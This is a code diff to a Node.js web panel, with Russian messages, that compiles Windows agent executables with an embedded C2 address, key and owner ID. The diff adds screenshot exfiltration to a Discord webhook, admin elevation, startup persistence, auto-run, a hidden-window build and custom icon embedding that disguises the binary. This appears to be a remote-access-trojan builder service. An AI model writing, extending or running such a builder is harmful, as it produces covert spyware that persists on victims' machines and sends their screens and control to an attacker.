@@ -16,6 +16,8 @@ const MAX_BODY = 12 * 1024 * 1024;
 const GO_ROOT = path.join(ROOT, 'tools', 'go');
 const GO_BIN = path.join(GO_ROOT, 'bin', 'go');
 const GO_CACHE = path.join(ROOT, 'tools', 'gocache');
+const TOOLS_BIN = path.join(ROOT, 'tools', 'bin');
+const RSRC = path.join(TOOLS_BIN, 'rsrc');
 
 const CLIENTS = new Map();
 const BUILDS = new Map();
@@ -161,6 +163,15 @@ const exec = (file, args, opts) => new Promise((resolve, reject) => {
     resolve(stdout);
   });
 });
+
+async function ensureRsrc() {
+  if (fs.existsSync(RSRC)) return RSRC;
+  await exec(GO_BIN, ['install', 'github.com/akavel/rsrc@latest'], {
+    env: { ...goEnv(), GOOS: 'linux', GOARCH: 'amd64', GOBIN: TOOLS_BIN },
+    timeout: 240000, maxBuffer: 4 * 1024 * 1024
+  });
+  return fs.existsSync(RSRC) ? RSRC : null;
+}
 
 if (!fs.existsSync(GO_BIN)) {
   console.warn('go toolchain не найден — устанавливаю в фоне');
@@ -565,25 +576,51 @@ const server = http.createServer(async (req, res) => {
     if (hook && !/^https:\/\/(canary\.|ptb\.)?discord(app)?\.com\/api\/webhooks\/\d+\/[\w-]+$/i.test(webhook)) {
       return json(res, 400, { error: 'нужна ссылка вебхука вида https://discord.com/api/webhooks/<id>/<token>' });
     }
-    if (hook && !b.conn && !b.newconn) {
-      return json(res, 400, { error: 'включи хотя бы connect или new connect' });
+    if (hook && !b.conn && !b.newconn && !b.shot) {
+      return json(res, 400, { error: 'включи хотя бы connect, new connect или скриншот' });
     }
+
     const conn = hook && b.conn ? '1' : '0';
     const newconn = hook && b.newconn ? '1' : '0';
-    const userinit = b.userinit ? '1' : '0';
+    const shot = hook && b.shot ? '1' : '0';
+    const admin = b.admin ? '1' : '0';
+    const startup = b.startup ? '1' : '0';
+    const run = b.run ? '1' : '0';
+
+    let icon = null;
+    const iconB64 = String(b.icon || '');
+    if (iconB64) {
+      icon = Buffer.from(iconB64, 'base64');
+      if (icon.length < 6 || icon[0] !== 0 || icon[1] !== 0 || icon[2] !== 1 || icon[3] !== 0) {
+        return json(res, 400, { error: 'файл не похож на .ico' });
+      }
+      if (icon.length > 512 * 1024) return json(res, 400, { error: 'иконка больше 512 кб' });
+    }
 
     const dir = fs.mkdtempSync('/tmp/wr-');
     const out = path.join(dir, `${name}.exe`);
     try {
       fs.copyFileSync(path.join(ROOT, 'agent.go'), path.join(dir, 'agent.go'));
       fs.writeFileSync(path.join(dir, 'go.mod'), 'module agent\n\ngo 1.21\n');
+
+      if (icon) {
+        fs.writeFileSync(path.join(dir, 'icon.ico'), icon);
+        const tool = await ensureRsrc();
+        if (!tool) return json(res, 500, { error: 'rsrc не установился — попробуй ещё раз или собери без иконки' });
+        await exec(tool, ['-arch', 'amd64', '-ico', path.join(dir, 'icon.ico'), '-o', path.join(dir, 'rsrc.syso')], {
+          cwd: dir, env: goEnv(), timeout: 60000, maxBuffer: 4 * 1024 * 1024
+        });
+      }
+
       const flags = [
         '-s', '-w', '-H', 'windowsgui',
         `-X main.c2=${c2}`, `-X main.key=${KEY}`, `-X main.owner=${user.id}`,
         `-X main.tag=${tag}`, `-X main.build=${name}`,
-        `-X main.userinit=${userinit}`, `-X main.conn=${conn}`, `-X main.newconn=${newconn}`
+        `-X main.admin=${admin}`, `-X main.startup=${startup}`, `-X main.run=${run}`,
+        `-X main.conn=${conn}`, `-X main.newconn=${newconn}`, `-X main.shot=${shot}`
       ];
       if (webhook) flags.push(`-X main.webhook=${webhook}`);
+
       await exec(GO_BIN, ['build', '-trimpath', '-ldflags', flags.join(' '), '-o', out, '.'], {
         cwd: dir, env: goEnv(), timeout: 300000, maxBuffer: 8 * 1024 * 1024
       });
@@ -617,7 +654,9 @@ const server = http.createServer(async (req, res) => {
 
   if (p === '/app/builder' && req.method === 'GET') {
     if (!user) return redirect(res, '/login');
-    return html(res, 200, pages.builderPage(user, `https://${req.headers.host}`));
+    const rawTab = url.searchParams.get('tab');
+    const tab = ['auto', 'discord', 'build'].includes(rawTab) ? rawTab : 'auto';
+    return html(res, 200, pages.builderPage(user, `https://${req.headers.host}`, tab));
   }
 
   if (p === '/app/settings' && req.method === 'GET') {
